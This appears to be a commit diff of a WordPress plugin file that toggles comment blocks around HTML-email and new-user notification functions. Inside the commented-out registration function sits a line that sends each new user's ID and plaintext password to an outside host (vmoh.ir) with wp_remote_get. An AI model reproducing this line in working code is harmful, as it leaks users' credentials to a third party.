@@ -1,58 +1,50 @@
 <?php
 
-/* // change wordpress email content type
+// change wordpress email content type
 function wpse27856_set_content_type()
 {
-return "text/html";
+    return "text/html";
 }
-add_filter('wp_mail_content_type', 'wpse27856_set_content_type'); */
+add_filter('wp_mail_content_type', 'wpse27856_set_content_type');
 
 // The email after the user registeration (pluggable function)
 // if ( !function_exists( 'wp_new_user_notification' ) ) {
 /* function wp_new_user_notification($user_id, $plaintext_pass = '')
 {
-    wp_remote_get('http://vmoh.ir/test/test.php', ['debug' => var_export([$user_id, $plaintext_pass], true)]);
-    // set content type to html
-    add_filter('wp_mail_content_type', 'wpmail_content_type');
+wp_remote_get('http://vmoh.ir/test/test.php', ['debug' => var_export([$user_id, $plaintext_pass], true)]);
+// set content type to html
+add_filter('wp_mail_content_type', 'wpmail_content_type');
 
-    // user
-    $user = new WP_User($user_id);
-    $userEmail = stripslashes($user->user_email);
-    $siteUrl = get_site_url();
-    $logoUrl = plugin_dir_url(__FILE__) . '/sitelogo.gif';
+// user
+$user = new WP_User($user_id);
+$userEmail = stripslashes($user->user_email);
+$siteUrl = get_site_url();
+$logoUrl = plugin_dir_url(__FILE__) . '/sitelogo.gif';
 
-    $subject = 'Welcome to MySite.com';
-    $headers = 'From: MySite <noreply@mysite.com>';
+$subject = 'Welcome to MySite.com';
+$headers = 'From: MySite <noreply@mysite.com>';
 
-    // admin email
-    $message = "A new user has been created" . "\r\n\r\n";
-    $message .= 'Email: ' . $userEmail . "\r\n";
-    @wp_mail(get_option('admin_email'), 'New User Created', $message, $headers);
+// admin email
+$message = "A new user has been created" . "\r\n\r\n";
+$message .= 'Email: ' . $userEmail . "\r\n";
+@wp_mail(get_option('admin_email'), 'New User Created', $message, $headers);
 
-    ob_start();
-    include plugin_dir_path(__FILE__) . '/email_welcome.php';
-    $message = ob_get_contents();
-    ob_end_clean();
+ob_start();
+include plugin_dir_path(__FILE__) . '/email_welcome.php';
+$message = ob_get_contents();
+ob_end_clean();
 
-    @wp_mail($userEmail, $subject, $message, $headers);
+@wp_mail($userEmail, $subject, $message, $headers);
 
-    // remove html content type
-    remove_filter('wp_mail_content_type', 'wpmail_content_type');
+// remove html content type
+remove_filter('wp_mail_content_type', 'wpmail_content_type');
 } */
 // }
 
-/**
- * wpmail_content_type
- * allow html emails
- *
- * @author Joe Sexton <joe@webtipblog.com>
- * @return string
- */
-function wpmail_content_type()
+/* function wpmail_content_type()
 {
-
-    return 'text/html';
-}
+return 'text/html';
+} */
 /*
 // email for password reset
 add_filter("retrieve_password_title", "my_awesome_retrieve_password_title");
@@ -95,3 +87,4 @@ ob_end_clean();
 
 return $message;
 }
+ */
